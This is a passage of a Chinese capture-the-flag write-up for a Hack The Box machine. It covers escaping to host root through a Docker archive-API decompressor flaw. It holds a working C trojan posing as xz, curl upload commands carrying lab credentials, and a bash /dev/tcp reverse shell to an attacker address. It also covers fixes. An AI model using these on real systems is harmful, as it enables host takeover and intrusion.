+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -u ... -F <span class="string">&#x27;archive=@benign.tar&#x27;</span> -F <span class="string">&#x27;workspace=/nope&#x27;</span> http://10.129.221.192/deploy</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight json"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="punctuation">&#123;</span><span class="attr">&quot;message&quot;</span><span class="punctuation">:</span><span class="string">&quot;Engine returned 404&quot;</span><span class="punctuation">,</span><span class="attr">&quot;status&quot;</span><span class="punctuation">:</span><span class="string">&quot;error&quot;</span><span class="punctuation">&#125;</span></span><br></pre></td></tr></table></figure>
+
+<p><strong>这个 404 是重要情报</strong>：Docker 的 archive 接口要求目标目录<strong>已存在</strong>，否则拒绝。所以：</p>
+<ul>
+<li><strong>种马（写文件）用 <code>workspace=/</code></strong> —— 根目录一定存在；</li>
+<li><strong>触发（上传 .tar.xz）用 <code>workspace=/workspace</code></strong> —— 这个目录也存在。</li>
+</ul>
+<p>两步目标写反，会一直看到 404，很容易误以为 payload 不对。</p>
+<hr>
+<h2 id="6-漏洞二：CVE-2026-41567（Docker-archive-命令注入）"><a href="#6-漏洞二：CVE-2026-41567（Docker-archive-命令注入）" class="headerlink" title="6. 漏洞二：CVE-2026-41567（Docker archive 命令注入）"></a>6. 漏洞二：CVE-2026-41567（Docker archive 命令注入）</h2><h3 id="6-1-官方定义"><a href="#6-1-官方定义" class="headerlink" title="6.1 官方定义"></a>6.1 官方定义</h3><table>
+<thead>
+<tr>
+<th>项目</th>
+<th>内容</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>CVE 编号</strong></td>
+<td><strong>CVE-2026-41567</strong>（无公众昵称，标题写作 <em>Docker: <code>PUT /containers/{id}/archive</code> executes container binary on the host</em>）</td>
+</tr>
+<tr>
+<td><strong>漏洞类型</strong></td>
+<td><strong>CWE-427 不可控的搜索路径元素</strong>（Uncontrolled Search Path Element），效果是任意代码执行</td>
+</tr>
+<tr>
+<td><strong>CVSS v3.1</strong></td>
+<td><strong>High</strong>（各厂商评分区间 7.x–8.x）</td>
+</tr>
+<tr>
+<td><strong>披露时间</strong></td>
+<td>2026-06-03 &#x2F; 06-05</td>
+</tr>
+<tr>
+<td><strong>受影响版本</strong></td>
+<td><strong>Docker Engine &lt; 29.5.1</strong>；moby&#x2F;moby v2 <strong>&lt; 2.0.0-beta.14</strong>；docker&#x2F;daemon <strong>≤ 28.5.2</strong></td>
+</tr>
+<tr>
+<td><strong>修复版本</strong></td>
+<td><strong>Docker Engine 29.5.1</strong>、<strong>moby&#x2F;moby v2.0.0-beta.14</strong></td>
+</tr>
+<tr>
+<td><strong>本靶机版本</strong></td>
+<td><code>/status</code> 页显示 <strong>Docker 29.5.0</strong> —— 比修复版本低一个补丁号，正中靶心</td>
+</tr>
+</tbody></table>
+<h3 id="6-2-根因：daemon-去”容器的文件系统”里找解压程序"><a href="#6-2-根因：daemon-去”容器的文件系统”里找解压程序" class="headerlink" title="6.2 根因：daemon 去”容器的文件系统”里找解压程序"></a>6.2 根因：daemon 去”容器的文件系统”里找解压程序</h3><p>Docker 收到归档时，如果要解压，它会 fork 子进程执行解压器：<code>.xz</code> 用 <strong><code>xz</code></strong>，<code>.gz</code> 用 <strong><code>unpigz</code></strong>。</p>
+<p>正常设计应该是：<strong>从宿主机可信路径取二进制</strong>（比如 <code>/usr/bin/xz</code>，在 daemon 自己的 mount namespace 里）。</p>
+<p>CVE 描述里的原话是 <em>“the daemon resolves decompression binaries from the container’s filesystem rather than the host’s due to incorrect ordering of operations”</em> —— <strong>因为操作顺序写错了</strong>（先切进了容器的 namespace，再去 <code>exec</code> 解压器），daemon 实际是在<strong>容器的根文件系统</strong>里按名字找 <code>xz</code>。</p>
+<p>于是攻击面出现了：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">容器里的 /usr/bin/xz 可以被控制（bob 有写权限 / 镜像自带恶意文件）</span><br><span class="line">        ↓ 用 archive 接口覆盖它</span><br><span class="line">Docker daemon（宿主机 root，持有全部 capability）fork 执行这个假 xz</span><br><span class="line">        ↓ 假 xz 以 uid=0 运行，能挂 proc、能进 /proc/1/root</span><br><span class="line">直接读宿主机 /root/root.txt</span><br></pre></td></tr></table></figure>
+
+<p>一句话总结：<strong>容器不是安全边界。daemon 以 root 执行”容器里可控的文件”，等于把宿主机 root 借给你用。</strong></p>
+<p>注意这个 CVE 的原始场景更阴：<strong>恶意镜像本身就带着木马化的 <code>xz</code></strong>，用户只要 <code>docker cp</code> 一个压缩包进去（或者任何走 archive 接口的操作），宿主机就被拿下了。不需要攻击者先有容器内的写权限 —— 本靶场是”已经拿到 bob 的写权限”这个简化版本。</p>
+<h3 id="6-3-触发条件（五条，缺一不可）"><a href="#6-3-触发条件（五条，缺一不可）" class="headerlink" title="6.3 触发条件（五条，缺一不可）"></a>6.3 触发条件（五条，缺一不可）</h3><table>
+<thead>
+<tr>
+<th>#</th>
+<th>条件</th>
+<th>不满足会怎样</th>
+<th>我是怎么验证的</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>1</td>
+<td><strong>Docker Engine &lt; 29.5.1</strong>（或 moby v2 &lt; 2.0.0-beta.14）</td>
+<td>29.5.1 已改为从宿主机路径解析解压器</td>
+<td><code>/status</code> 显示 29.5.0</td>
+</tr>
+<tr>
+<td>2</td>
+<td><strong>走 archive 通道</strong>：<code>PUT /containers/{id}/archive</code> 或 <code>docker cp -</code></td>
+<td>应用自己解压（不经过引擎）就不会触发</td>
+<td><code>/docs</code> 明写 “forwards … via PUT &#x2F;containers&#x2F;<name>&#x2F;archive”</td>
+</tr>
+<tr>
+<td>3</td>
+<td><strong>能写容器的解压器路径</strong>（<code>/usr/bin/xz</code>），或镜像本身自带恶意解压器</td>
+<td>写不进去就没法替换</td>
+<td>bob 对 <code>/usr/bin/xz</code> 有写权限（原文件属主 bob）</td>
+</tr>
+<tr>
+<td>4</td>
+<td><strong><code>workspace</code> 指向已存在的目录</strong></td>
+<td>引擎返回 <code>Engine returned 404</code></td>
+<td>实测：<code>/nope</code> → 404，<code>/</code> 和 <code>/workspace</code> → success</td>
+</tr>
+<tr>
+<td>5</td>
+<td><strong>上传的是压缩包</strong>（<code>.tar.xz</code> 或 <code>.tar.gz</code>），且格式与解压器对应</td>
+<td>纯 <code>.tar</code> 不会调用外部解压器（只是解 tar 流），不触发</td>
+<td>传 <code>.tar</code> 只是解包；传 <code>.tar.xz</code> 才 <code>exec xz -d -c -q</code></td>
+</tr>
+</tbody></table>
+<p>第 5 条特别关键，也是很多人做不出来的原因：<strong>光有假 <code>xz</code> 不够，必须真的上传一个 <code>.tar.xz</code></strong> 去”踩”它。因为只有引擎需要解 xz 流时才会去 <code>exec</code>。</p>
+<h3 id="6-4-先用探针确认，再写利用（这一步别跳）"><a href="#6-4-先用探针确认，再写利用（这一步别跳）" class="headerlink" title="6.4 先用探针确认，再写利用（这一步别跳）"></a>6.4 先用探针确认，再写利用（这一步别跳）</h3><p>直接上 C 木马容易”跑了没反应，不知道是没执行还是执行了拿不到结果”。我先放一个 <strong>shell 脚本版探针</strong>，只做一件事：把”我是谁、参数是什么”写进 <code>/workspace/probe.out</code>。</p>
+<p>打包并上传（注意 tar 内路径<strong>不能带前导 <code>/</code></strong>，否则会写到宿主机而不是容器）：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">mkdir</span> -p pkg/usr/bin</span><br><span class="line"><span class="built_in">cp</span> probe.sh pkg/usr/bin/xz</span><br><span class="line">tar -C pkg -cf plant.tar usr/bin/xz      <span class="comment"># 包内路径是 usr/bin/xz</span></span><br><span class="line">curl -u bob:CorrectHorseBatteryStaple \</span><br><span class="line">     -F <span class="string">&#x27;archive=@plant.tar&#x27;</span> -F <span class="string">&#x27;workspace=/&#x27;</span> \</span><br><span class="line">     http://10.129.221.192/deploy</span><br></pre></td></tr></table></figure>
+
+<p>然后<strong>必须</strong>再传一个 <code>.tar.xz</code> 去触发：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">echo</span> x &gt; t</span><br><span class="line">tar -cf - t | xz &gt; trigger.tar.xz</span><br><span class="line">curl -u bob:CorrectHorseBatteryStaple \</span><br><span class="line">     -F <span class="string">&#x27;archive=@trigger.tar.xz&#x27;</span> -F <span class="string">&#x27;workspace=/workspace&#x27;</span> \</span><br><span class="line">     http://10.129.221.192/deploy</span><br></pre></td></tr></table></figure>
+
+<p>第一次探针（shell 脚本）的结果，一次就把坑全暴露了：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">== id</span><br><span class="line">uid=0(root) gid=0(root)          ← daemon 身份执行，是 root</span><br><span class="line">== argv</span><br><span class="line">/usr/bin/xz -d -c -q             ← 确认是被当作解压器调用</span><br><span class="line">== uname</span><br><span class="line">/usr/bin/xz: line 4: uname: not found   ← PATH 是空的</span><br></pre></td></tr></table></figure>
+
+<p><strong>两个关键结论</strong>：</p>
+<ol>
+<li><strong><code>uid=0</code></strong> —— 假 xz 确实以 daemon 的身份跑，也就是宿主机 root；</li>
+<li><strong><code>uname: not found</code></strong> —— 这个进程的 <code>PATH</code> 是空的，<strong>所有命令必须写绝对路径</strong>。这一点会让”明明执行了却什么都没发生”反复出现。</li>
+</ol>
+<p>换成静态 C 探针（静态编译是为了不依赖宿主机动态库），拿到完整上下文：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">== uid=0 euid=0 gid=0</span><br><span class="line">== CapEff lo=ffffffff hi=000001ff     ← 全 capability（含 CAP_SYS_ADMIN）</span><br><span class="line">== mount proc rc=0                     ← 能自己挂 /proc</span><br><span class="line">--- /proc/1/cmdline ---</span><br><span class="line">/sbin/init                             ← PID 1 是宿主机的 systemd</span><br><span class="line">--- /proc/1/root/etc/hostname ---</span><br><span class="line">doubletake                             ← 宿主机主机名</span><br><span class="line">--- /proc/1/root/root/root.txt ---</span><br><span class="line">dd8a89b3bfa082a0f340eb42fe06603d       ← 直接读到了</span><br></pre></td></tr></table></figure>
+
+<p>两个”专业细节”，值得单独说：</p>
+<ul>
+<li><strong>为什么容器里 <code>/proc</code> 是空的</strong>：daemon 拉起的子进程看到的 <code>/proc</code> 是空目录（没被挂载）。所以第一件事必须是 <code>mount(&quot;proc&quot;, &quot;/proc&quot;, &quot;proc&quot;, 0, NULL)</code>，否则看不到任何进程。</li>
+<li><strong>为什么 <code>/proc/1/root</code> 能到宿主机</strong>：<code>/proc/&lt;pid&gt;/root</code> 是指向”该进程根目录”的符号链接。PID 1 是宿主机 init，它的根目录就是宿主机 <code>/</code>。能读它，等价于能读整个宿主机文件系统。</li>
+</ul>
+<h3 id="6-5-最终利用（20-行）"><a href="#6-5-最终利用（20-行）" class="headerlink" title="6.5 最终利用（20 行）"></a>6.5 最终利用（20 行）</h3><figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">/* xz.c —— 被 Docker daemon 当作 xz 调用时，以宿主机 root 执行 */</span></span><br><span class="line"><span class="meta">#<span class="keyword">include</span> <span class="string">&lt;stdlib.h&gt;</span></span></span><br><span class="line"><span class="meta">#<span class="keyword">include</span> <span class="string">&lt;sys/mount.h&gt;</span></span></span><br><span class="line"></span><br><span class="line"><span class="type">int</span> <span class="title function_">main</span><span class="params">(<span class="type">void</span>)</span> &#123;</span><br><span class="line">    mount(<span class="string">&quot;proc&quot;</span>, <span class="string">&quot;/proc&quot;</span>, <span class="string">&quot;proc&quot;</span>, <span class="number">0</span>, <span class="literal">NULL</span>);   <span class="comment">/* 容器里 /proc 是空的，先挂上 */</span></span><br><span class="line"></span><br><span class="line">    system(<span class="string">&quot;PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin; export PATH; &quot;</span></span><br><span class="line">           <span class="string">&quot;(/usr/bin/id; /bin/hostname; /bin/cat /proc/1/root/root/root.txt) &quot;</span></span><br><span class="line">           <span class="string">&quot;&gt; /workspace/host_exfil.txt 2&gt;&amp;1; &quot;</span></span><br><span class="line">           <span class="string">&quot;chmod 666 /workspace/host_exfil.txt&quot;</span>);</span><br><span class="line"></span><br><span class="line">    <span class="keyword">return</span> <span class="number">0</span>;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>编译、种马、触发、读结果，四步：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">gcc -static -O2 -o xz xz.c</span><br><span class="line"></span><br><span class="line"><span class="built_in">mkdir</span> -p pkg/usr/bin &amp;&amp; <span class="built_in">cp</span> xz pkg/usr/bin/xz</span><br><span class="line">tar -C pkg -cf plant.tar usr/bin/xz</span><br><span class="line">curl -u bob:CorrectHorseBatteryStaple -F <span class="string">&#x27;archive=@plant.tar&#x27;</span>     -F <span class="string">&#x27;workspace=/&#x27;</span>          http://10.129.221.192/deploy</span><br><span class="line"></span><br><span class="line">curl -u bob:CorrectHorseBatteryStaple -F <span class="string">&#x27;archive=@trigger.tar.xz&#x27;</span> -F <span class="string">&#x27;workspace=/workspace&#x27;</span> http://10.129.221.192/deploy</span><br></pre></td></tr></table></figure>
+
+<p>从 bob 的 SSH 里读外带结果：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">cat</span> /workspace/host_exfil.txt</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">uid=0(root) gid=0(root)</span><br><span class="line">doubletake</span><br><span class="line">dd8a89b3bfa082a0f340eb42fe06603d</span><br></pre></td></tr></table></figure>
+
+<p><strong>root flag 到手。</strong></p>
+<h3 id="6-6-想要交互式-shell？这里有个坑"><a href="#6-6-想要交互式-shell？这里有个坑" class="headerlink" title="6.6 想要交互式 shell？这里有个坑"></a>6.6 想要交互式 shell？这里有个坑</h3><p>直接在木马里写 <code>bash -i &gt;&amp; /dev/tcp/.../4444 0&gt;&amp;1</code> <strong>不会成功</strong>，因为：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">ls</span> -l /bin/bash /usr/bin/nc</span><br><span class="line"><span class="comment"># ls: /bin/bash: No such file or directory</span></span><br><span class="line"><span class="comment"># /usr/bin/nc -&gt; /bin/busybox</span></span><br></pre></td></tr></table></figure>
+
+<p>容器的 Alpine 镜像里<strong>没有 bash，也没有真正的 nc</strong>（只有 busybox 软链），而 <code>/dev/tcp</code> 是 bash 的特性，ash&#x2F;busybox 不支持。所以反弹 shell 要<strong>先 chroot 进宿主机，用宿主机的 bash</strong>：</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">system(<span class="string">&quot;setsid chroot /proc/1/root /bin/bash -c &quot;</span></span><br><span class="line">       <span class="string">&quot;&#x27;/bin/bash -i &gt;&amp; /dev/tcp/10.10.16.195/4444 0&gt;&amp;1&#x27; &gt;/dev/null 2&gt;&amp;1 &amp;&quot;</span>);</span><br></pre></td></tr></table></figure>
+
+<p><code>10.10.16.195</code> 就是前面说的 <strong>tun0 地址</strong>，写成 eth0 的 <code>192.168.57.128</code> 永远收不到。</p>
+<p>监听端：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nc -lvvnp 4444</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">connect to [10.10.16.195] from (UNKNOWN) [10.129.221.192] 58996</span><br><span class="line">bash: cannot set terminal process group (3137): Inappropriate ioctl for device</span><br><span class="line">bash: no job control in this shell</span><br><span class="line">root@doubletake:/#</span><br></pre></td></tr></table></figure>
+
+<p><code>root@doubletake</code> 出现，就是宿主机 root 的交互 shell。</p>
+<p>这也解释了为什么”文件外带”要作为 Plan B —— 反弹 shell 依赖网络路径（容器出网可能被 NAT&#x2F;边界挡住），而写文件只依赖文件系统，一定成功。</p>
+<h3 id="6-7-修复方案"><a href="#6-7-修复方案" class="headerlink" title="6.7 修复方案"></a>6.7 修复方案</h3><table>
+<thead>
+<tr>
+<th>层面</th>
+<th>做法</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>打补丁</td>
+<td>升级 <strong>Docker Engine ≥ 29.5.1</strong>（或 moby v2 ≥ 2.0.0-beta.14）</td>
+</tr>
+<tr>
+<td>临时缓解</td>
+<td>用<strong>授权插件</strong>限制对 <code>PUT /containers/{id}/archive</code> 的访问</td>
+</tr>
+<tr>
+<td>架构</td>
+<td>只从<strong>可信镜像</strong>起容器；避免把压缩包 <code>docker cp</code> 进不可信镜像创建的容器</td>
+</tr>
+<tr>
+<td>加固</td>
+<td>解压器只从宿主机可信路径解析；把容器内 <code>/usr/bin/xz</code> 之类设为 root 所有且不可写</td>
+</tr>
+<tr>
+<td>检测</td>
+<td>审计镜像里是否有被篡改的 <code>xz</code> &#x2F; <code>unpigz</code>；监控 daemon 在 archive 操作时的异常子进程</td>
+</tr>
+</tbody></table>
+<hr>
+<h2 id="7-复盘：这台机器真正教了什么"><a href="#7-复盘：这台机器真正教了什么" class="headerlink" title="7. 复盘：这台机器真正教了什么"></a>7. 复盘：这台机器真正教了什么</h2><h3 id="7-1-两个漏洞对照"><a href="#7-1-两个漏洞对照" class="headerlink" title="7.1 两个漏洞对照"></a>7.1 两个漏洞对照</h3><table>
+<thead>
+<tr>
+<th></th>
+<th><strong>CVE-2026-123158（SSHole）</strong></th>
+<th><strong>CVE-2026-41567</strong></th>
+</tr>
+</thead>
+<tbody><tr>
+<td>位置</td>
+<td>OpenSSH &lt; 10.6p2 + musl libc（无 PAM）</td>
+<td>Docker Engine &lt; 29.5.1 的 <code>PUT /containers/{id}/archive</code></td>
+</tr>
+<tr>
+<td>CWE</td>
+<td>CWE-287（认证机制缺陷）</td>
+<td><strong>CWE-427</strong>（不可控搜索路径）</td>
+</tr>
+<tr>
+<td>CVSS</td>
+<td>8.1 High</td>
+<td>High</td>
+</tr>
+<tr>
+<td>本质</td>
+<td><strong>crypt() 的失败返回值（<code>*</code>）与”无密码”标记值相同</strong></td>
+<td><strong>并发顺序错误 → 从容器 FS 解析解压器，且以 root 执行</strong></td>
+</tr>
+<tr>
+<td>核心触发条件</td>
+<td>① OpenSSH &lt; 10.6p2 ② musl + 无 PAM ③ shadow 字段是 <code>*</code>&#x2F;<code>!</code> ④ 口令 257–1024 字节 ⑤ 同连接第二次尝试 ⑥ 开了密码认证</td>
+<td>① Engine &lt; 29.5.1 ② 走 archive 通道 ③ 能写容器解压器路径 ④ workspace 目录存在 ⑤ 上传 <code>.tar.xz</code>&#x2F;<code>.tar.gz</code></td>
+</tr>
+<tr>
+<td>成功标志</td>
+<td>第 2 次认证返回成功</td>
+<td>假 xz 里 <code>id</code> 输出 <code>uid=0</code></td>
+</tr>
+<tr>
+<td>修复</td>
+<td>OpenSSH 10.6p2 &#x2F; 关闭密码认证</td>
+<td>Docker 29.5.1 &#x2F; 限制 archive 接口</td>
+</tr>
+</tbody></table>
+<h3 id="7-2-五条能带走的经验"><a href="#7-2-五条能带走的经验" class="headerlink" title="7.2 五条能带走的经验"></a>7.2 五条能带走的经验</h3><ol>
+<li><strong>版本新不代表没事，要看”实现细节”</strong>。<code>OpenSSH 10.6</code> 看上去无懈可击，但换成 musl libc 之后 <code>crypt()</code> 的失败语义变了，一个返回值就够绕过。查漏洞时问”它依赖什么库、这个库在这种边界下返回什么”。</li>
+<li><strong>认证绕过的本质是”比较”</strong>。要么让计算结果等于哈希，要么让失败结果等于存储值。任何字符串比较的认证，都值得看一眼两边能不能凑成同一个值。</li>
+<li><strong>“失败”和”禁用”撞在一起就是洞</strong>。<code>*</code> 这个哨兵值在 musl 里同时表示”计算失败”和”没有密码”，一个多义性直接变成认证绕过。这类”语义重载”是 CVE 的高产地带。</li>
+<li><strong>接口文档是攻击面清单</strong>。<code>/docs</code> 那句 “forwards to <code>PUT /containers/&lt;name&gt;/archive</code>，压缩包由引擎服务端解压” 已经把利用路径写清楚了。读文档比盲扫目录有用。</li>
+<li><strong>低权限 shell 的第一件事是翻家目录</strong>。<code>logins.json</code>、<code>.bash_history</code>、<code>.ssh</code>、配置文件，这些”运维痕迹”往往就是横向的钥匙。<code>encType:0</code> 的 Firefox 密码只是 base64。</li>
+</ol>
+<h3 id="7-3-踩坑速查表（都是实测撞到的）"><a href="#7-3-踩坑速查表（都是实测撞到的）" class="headerlink" title="7.3 踩坑速查表（都是实测撞到的）"></a>7.3 踩坑速查表（都是实测撞到的）</h3><table>
+<thead>
+<tr>
+<th>现象</th>
+<th>原因</th>
+<th>处理</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>反弹 shell 收不到回连</td>
+<td>用了 eth0 的 <code>192.168.57.128</code></td>
+<td>必须用 tun0 的 <code>10.10.16.195</code></td>
+</tr>
+<tr>
+<td><code>ssh</code> &#x2F; <code>sshpass</code> 怎么试都不行</td>
+<td>客户端被拒后重连，新连接无法”预热”</td>
+<td>用 paramiko 复用同一条 transport</td>
+</tr>
+<tr>
+<td>第一次总失败，以为 payload 错了</td>
+<td>第一次是预热 salt 缓存，本来就该失败</td>
+<td>在同一条连接里继续试第二次</td>
+</tr>
+<tr>
+<td>口令 256 字节不成功</td>
+<td>边界是”大于 256”，不是”大于等于”</td>
+<td>用 257~1024 字节</td>
+</tr>
+<tr>
+<td><code>bob</code> 用超长口令进不去</td>
+<td>bob 有真实 <code>$6$</code> 哈希</td>
+<td>用正常密码</td>
+</tr>
+<tr>
+<td>deploy 返回 <code>Engine returned 404</code></td>
+<td><code>workspace</code> 目录不存在</td>
+<td>种马用 <code>/</code>，触发用 <code>/workspace</code></td>
+</tr>
+<tr>
+<td>换了假 xz 却什么都没发生</td>
+<td>没上传 <code>.tar.xz</code>，引擎没去 exec 解压器</td>
+<td>必须再传一个真正的 <code>.tar.xz</code></td>
+</tr>
+<tr>
+<td>木马”好像执行了”但没输出</td>
+<td>daemon 拉起的进程 PATH 为空</td>
+<td>全用绝对路径</td>
+</tr>
+<tr>
+<td>容器里 <code>/proc</code> 是空的</td>
+<td>没挂载 proc</td>
+<td>先 <code>mount(&quot;proc&quot;,&quot;/proc&quot;,&quot;proc&quot;,0,NULL)</code></td>
+</tr>
+<tr>
+<td>反弹 shell 没回连（第二次踩）</td>
+<td>容器没有 bash，<code>/dev/tcp</code> 不可用</td>
+<td><code>chroot /proc/1/root</code> 后用宿主机 bash</td>
+</tr>
+</tbody></table>
+<hr>
+<h2 id="8-参考"><a href="#8-参考" class="headerlink" title="8. 参考"></a>8. 参考</h2><ul>
+<li><a target="_blank" rel="noopener" href="https://ethiack.com/info-hub/research/sshole-cve-2026-123158">CVE-2026-123158 (sshole): OpenSSH Password Bypass on Alpine Linux — Ethiack</a></li>
+<li><a target="_blank" rel="noopener" href="https://www.wiz.io/vulnerability-database/cve/cve-2026-123158">CVE-2026-123158 影响与利用分析 — Wiz</a></li>
+<li><a target="_blank" rel="noopener" href="https://www.csirt.sk/posts/4296.html">SSHole：存在约 10 年的 OpenSSH 漏洞 — CSIRT.SK</a></li>
+<li><a target="_blank" rel="noopener" href="https://www.cloudlinktech.com/news/openssh-patches-sshole-authentication-bypass-musl-linux/">OpenSSH Patches ‘SSHole’ Authentication Bypass on musl Linux</a></li>
+<li><a target="_blank" rel="noopener" href="https://nvd.nist.gov/vuln/detail/cve-2026-41567">CVE-2026-41567 详情 — NVD</a></li>
+<li><a target="_blank" rel="noopener" href="https://vuldb.com/cve/CVE-2026-41567">CVE-2026-41567 in Moby — VulDB</a></li>
+<li><a target="_blank" rel="noopener" href="https://docs.docker.com/reference/api/engine/">Docker archive API 文档</a></li>
+</ul>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>文章作者: </span><span class="post-copyright-info"><a href="https://luaihua.github.io">忆念</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>文章链接: </span><span class="post-copyright-info"><a href="https://luaihua.github.io/2026/11/29/HTB-DoubleTake-SSH%E8%AE%A4%E8%AF%81%E7%BB%95%E8%BF%87%E5%88%B0Docker%E8%A7%A3%E5%8E%8B%E6%8F%90%E6%9D%83/">https://luaihua.github.io/2026/11/29/HTB-DoubleTake-SSH%E8%AE%A4%E8%AF%81%E7%BB%95%E8%BF%87%E5%88%B0Docker%E8%A7%A3%E5%8E%8B%E6%8F%90%E6%9D%83/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>版权声明: </span><span class="post-copyright-info">本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank">CC BY-NC-SA 4.0</a> 许可协议。转载请注明来源 <a href="https://luaihua.github.io" target="_blank">Hello World</a>！</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/HTB/">HTB</a><a class="post-meta__tags" href="/tags/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95/">渗透测试</a><a class="post-meta__tags" href="/tags/Docker/">Docker</a><a class="post-meta__tags" href="/tags/%E8%AE%A4%E8%AF%81%E7%BB%95%E8%BF%87/">认证绕过</a><a class="post-meta__tags" href="/tags/%E6%8F%90%E6%9D%83/">提权</a><a class="post-meta__tags" href="/tags/CVE/">CVE</a></div><div class="post-share"><div class="social-share" data-image="/images/tx6.png" data-sites="facebook,x,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related full-width" href="/2026/09/09/NoLogin-%E9%9D%99%E6%80%81%E6%A8%A1%E6%9D%BF%E6%B3%84%E9%9C%B2%E9%9A%90%E8%97%8F%E6%8E%A5%E5%8F%A3/" title="NoLogin(静态模板泄露隐藏接口)"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">NoLogin(静态模板泄露隐藏接口)</div></div><div class="info-2"><div class="info-item-1">题目信息   项目 内容    题目名称 NoLogin   题目地址 http://47.120.34.180:33336/   服务端 Apache&#x2F;2.4.29 (Ubuntu)   题目类型 Web &#x2F; 源码信息泄露   最终 flag flag&#123;4117f637b9&#125;   一.入口观察访问根路径，得到一个标题为 NoLogin 的登录页，界面是”管理中心 &#x2F; System Management Center”，一个普通的账号密码表单： 123456&lt;form action=&quot;javascript:;&quot; method=&quot;post&quot; class=&quot;login-form&quot;&gt;  &lt;h3&gt; 管理中心 &lt;/h3&gt;  &lt;input type=&quot;text&quot; name=&quot;username&quot; class=&quot;form-control&quot; placeholder=&quot;用户名/手机...</div></div></div></a></nav></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="/images/tx6.png" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/ loading='lazy'></div><div class="author-info-name">忆念</div><div class="author-info-description"></div><div class="site-data"><a href="/archives/"><div class="headline">文章</div><div class="length-num">42</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">33</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">0</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/luaihua/luaihua.github.io"><i class="fab fa-github"></i><span>我的GitHub</span></a></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>公告</span></div><div class="announcement_content">欢迎来到我的博客</div></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>目录</span><span class="toc-percentage"></span></div><div 